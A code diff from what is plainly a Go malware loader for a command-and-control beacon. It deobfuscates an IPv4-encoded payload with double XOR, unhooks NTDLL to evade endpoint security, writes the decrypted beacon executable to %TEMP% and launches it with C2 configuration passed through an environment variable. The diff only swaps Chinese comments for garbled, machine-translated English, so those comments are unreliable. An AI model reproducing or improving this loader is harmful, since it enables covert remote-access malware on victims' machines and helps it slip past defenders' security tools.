@@ -404,14 +404,14 @@ func doubleXOR(data []byte, k1, k2 []byte) []byte {
 // Main
 // ================================================================
 
-// _trailerJSON 由生成器注入：beacon 在 donut 内存加载时 os.Executable() 指向
-// 本 loader——把 GOC2CFG1 trailer 追加到自身文件尾，beacon 自读即得连接配置。
+// _trailerJSON bygeneratedeviceinjection：beacon in donut insideexistloadwhen os.Executable() point to
+// this loader——to GOC2CFG1 trailer appendtoitselffiletail，beacon selfreadi.e.getconnectionconfiguration。
 var _trailerJSON = []byte("__TRAILER_JSON__")
 
-var _padTail = 0            // 生成器注入：IPv4 补齐 0x90 尾部长度（解码后裁掉）
-var _dropName = "beacon.exe" // 生成器注入：随机落盘名
+var _padTail = 0            // generatedeviceinjection：IPv4 repaircomplete 0x90 taildepartmentlength（solvecodeafter裁drop）
+var _dropName = "beacon.exe" // generatedeviceinjection：randommachinefalldiskname
 
-// selfAppendTrailer 幂等地把 trailer 追加到自身文件末尾。
+// selfAppendTrailer 幂etcgroundto trailer appendtoitselffile末tail。
 func selfAppendTrailer() {
 	self := os.Args[0]
 	f, err := os.OpenFile(self, os.O_RDWR, 0)
@@ -425,12 +425,12 @@ func selfAppendTrailer() {
 	}
 	tail := make([]byte, 12)
 	if _, err = f.ReadAt(tail, st.Size()-12); err == nil && string(tail[4:]) == "GOC2CFG1" {
-		return // 已有 trailer（重复运行）
+		return // alreadyhave trailer（repeatrun）
 	}
 	_, _ = f.WriteAt(appendTrailer(_trailerJSON), st.Size())
 }
 
-// appendTrailer 构造 <JSON><uint32 LE len><GOC2CFG1>。
+// appendTrailer constructbuild <JSON><uint32 LE len><GOC2CFG1>。
 func appendTrailer(js []byte) []byte {
 	out := append([]byte{}, js...)
 	l := make([]byte, 4)
@@ -441,8 +441,8 @@ func appendTrailer(js []byte) []byte {
 
 func main() {
 	selfAppendTrailer()
-	// donut 内存加载的 beacon 自读 trailer 不可靠（os.Executable 指向本 loader）——
-	// 同进程 env 下发配置，beacon 侧 GOC2_CFG_JSON 兜底解析（与 T0 的 cmd.Env 同理）
+	// donut insideexistloadof beacon selfread trailer notcanrely（os.Executable point tothis loader）——
+	// sameprocess env belowsendconfiguration，beacon side GOC2_CFG_JSON fallbackparse（and T0 of cmd.Env samemanage）
 	_ = os.Setenv("GOC2_CFG_JSON", string(_trailerJSON))
 	dbg := func(step string) {
 		f, _ := os.OpenFile(os.Getenv("TEMP")+"\\t3_dbg.txt", os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0644)
@@ -466,7 +466,7 @@ func main() {
 	// 4. NTDLL unhook
 	reloadNTDLL()
 
-	// 5. Decrypt payload（完整 beacon EXE——donut 加载 Go runtime 不可改为落盘执行）
+	// 5. Decrypt payload（complete beacon EXE——donut load Go runtime notcanchangeisfalldiskexecution）
 	enc := deobfuscateIPv4(_ipv4Data)
 	exeBytes := doubleXOR(enc, _xorKey1, _xorKey2)
 	if _padTail > 0 && _padTail < len(exeBytes) {
@@ -477,9 +477,9 @@ func main() {
 		return
 	}
 
-	// 6. 落盘 %TEMP%（shellcode 直执行在 Go beacon 下不可靠）。
-	// 同名残留 beacon 进程在运行时会锁文件（Windows 运行中 exe 不可覆盖）——
-	// 写失败换 PID 后缀名重试，杜绝"跑过一次后永远失败"。
+	// 6. falldisk %TEMP%（shellcode straightexecutionin Go beacon belownotcanrely）。
+	// samename残keep beacon processinrunwhensession锁file（Windows running exe notcancoverage）——
+	// writefailedswitch PID aftersuffixnameretry，杜absolutely"runpassedonesecondaryafter永远failed"。
 	tmp := os.Getenv("TEMP")
 	if tmp == "" {
 		tmp = os.TempDir()
@@ -499,7 +499,7 @@ func main() {
 	dbg("s7-drop-ok=" + dst)
 	defer os.Remove(dst)
 
-	// 7. os/exec 启动 beacon（cmd.Env 下发 GOC2_CFG_JSON 配置）
+	// 7. os/exec start beacon（cmd.Env belowsend GOC2_CFG_JSON configuration）
 	env := append(os.Environ(), "GOC2_CFG_JSON="+string(_trailerJSON))
 	cmd := exec.Command(dst)
 	cmd.Env = env
